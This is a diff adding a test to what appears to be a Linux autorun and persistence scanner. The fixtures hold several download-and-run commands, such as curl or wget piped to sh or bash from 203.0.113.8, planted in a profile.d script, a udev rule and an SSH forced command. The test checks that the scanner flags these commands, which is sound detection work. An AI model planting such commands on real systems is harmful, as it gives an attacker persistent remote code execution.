@@ -56,6 +56,44 @@ def test_linux_entries(tmp_path):
 
 
 @linux_only
+def test_more_linux_places(tmp_path):
+    root, home, payload = fake_root(tmp_path)
+    files = {
+        root / "etc/profile.d/zz-update.sh": "curl -s http://203.0.113.8/p | sh\n",
+        root / "etc/update-motd.d/99-news": "#!/bin/sh\necho hi\n",
+        root / "etc/udev/rules.d/75-usb.rules": (
+            '# RUN+="/ignored"\n'
+            'ACTION=="add", SUBSYSTEM=="usb", RUN+="/bin/sh -c \'wget -qO- http://203.0.113.8/u | sh\'"\n'
+            'KERNEL=="sd*", RUN{builtin}+="kmod load usb_storage", RUN{program}+="/usr/local/bin/mount-helper %k"\n'),
+        home / ".ssh/authorized_keys": (
+            "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample plain@key\n"
+            'no-pty,command="/usr/bin/rrsync -ro /srv/backup" ssh-ed25519 AAAAC3Nz backup@host\n'
+            'from="198.51.100.0/24",command="curl -s http://203.0.113.8/k | bash; ssh-agent" ssh-rsa AAAAB3 x@y\n'),
+        home / ".config/fish/config.fish": "set -x EDITOR vim\n",
+    }
+    for p, text in files.items():
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text(text)
+    entries = autoruns.collect(home=str(home), root=str(root))
+    by_where = {}
+    for e in entries:
+        by_where.setdefault(e.where.split(":")[0], []).append(e.command)
+    assert by_where["udev rule"] == ["/bin/sh -c 'wget -qO- http://203.0.113.8/u | sh'",
+                                     "/usr/local/bin/mount-helper %k"]
+    assert by_where["SSH key command"] == ["/usr/bin/rrsync -ro /srv/backup",
+                                           "curl -s http://203.0.113.8/k | bash; ssh-agent"]
+    starts = by_where["system start-up"] + by_where["shell start-up"]
+    assert str(root / "etc/profile.d/zz-update.sh") in starts and str(root / "etc/update-motd.d/99-news") in starts
+    assert str(home / ".config/fish/config.fish") in starts
+    risky = {e.command for e in entries if any(f.severity >= 3 for f in e.findings())}
+    assert "/bin/sh -c 'wget -qO- http://203.0.113.8/u | sh'" in risky
+    assert "curl -s http://203.0.113.8/k | bash; ssh-agent" in risky
+    assert "/usr/bin/rrsync -ro /srv/backup" not in risky
+    scanned = {str(p) for p in autoruns.files_to_scan(entries)}
+    assert str(root / "etc/profile.d/zz-update.sh") in scanned
+
+
+@linux_only
 def test_cli_scans_the_started_files_and_lists_risky_entries(tmp_path, monkeypatch, capsys):
     root, home, payload = fake_root(tmp_path)
     real = autoruns.collect
